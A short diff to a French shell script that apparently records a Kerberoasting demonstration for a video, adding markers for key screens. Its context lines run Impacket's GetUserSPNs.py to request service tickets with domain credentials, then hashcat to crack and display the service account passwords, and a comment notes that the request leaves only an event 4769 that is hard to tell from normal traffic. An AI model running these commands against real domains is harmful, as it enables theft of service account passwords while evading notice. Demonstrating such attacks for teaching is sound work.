@@ -62,6 +62,7 @@ HASHES="$DOSSIER_PREUVES/tgs.hash"
 # -request : demande effectivement un ticket pour chaque SPN trouve.
 # Cote controleur, cela ne produit qu'un 4769 par ticket, indiscernable
 # d'une utilisation normale sans supervision dediee.
+ECRAN_CLE=1   # etape cle de la video : les tickets de service
 trace '02-getuserspns-tickets' \
     GetUserSPNs.py "$DOMAINE_FQDN/$UTILISATEUR:$MOTDEPASSE" \
         -dc-ip "$DC_IP" \
@@ -172,6 +173,7 @@ trace '05-hashcat-hybride' \
         --force --potfile-path "$POTFILE"
 
 ECRAN_FILTRE=filtre_motdepasse
+ECRAN_CLE=1   # etape cle de la video : les mots de passe de service casses
 trace '06-hashcat-resultats-final' \
     hashcat -m "$MODE" "$HASHES" --show --potfile-path "$POTFILE"
 
